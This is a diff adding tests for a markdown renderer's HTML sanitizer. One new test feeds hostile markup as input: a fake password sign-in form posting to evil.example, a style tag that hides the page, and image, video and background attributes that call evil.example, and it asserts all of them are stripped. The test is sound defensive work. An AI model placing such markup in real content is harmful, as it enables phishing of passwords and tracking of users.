@@ -36,3 +36,24 @@ test('links open in a tab that cannot reach back', () => {
   assert.match(html, /target="_blank"/);
   assert.match(html, /rel="noopener noreferrer"/);
 });
+
+test('a text cannot restyle the panel, ask for a password or call another site', () => {
+  const html = renderMarkdown([
+    '<style>body { display: none }</style>',
+    '<form action="https://evil.example"><input type="password" name="p"><button>Sign in</button></form>',
+    '<img srcset="https://evil.example/x 1x"> <img src="/a.png" srcset="https://evil.example/y 1x">',
+    '<video poster="https://evil.example/p" src="https://evil.example/v"></video>',
+    '<p style="position: fixed; inset: 0; background: url(https://evil.example/z)">over</p>',
+    '<table background="https://evil.example/b"><tr><td>cell</td></tr></table>',
+  ].join('\n\n'));
+  assert.doesNotMatch(html, /evil\.example/);
+  assert.doesNotMatch(html, /<(style|form|input|button|video)/i);
+  assert.doesNotMatch(html, /style=/i);
+  assert.match(html, /over/);
+  assert.match(html, /src="\/a\.png"/);
+});
+
+test('keeps the boxes of a task list', () => {
+  const html = renderMarkdown('- [x] done\n- [ ] not yet');
+  assert.match(html, /<input[^>]*type="checkbox"[^>]*>/);
+});
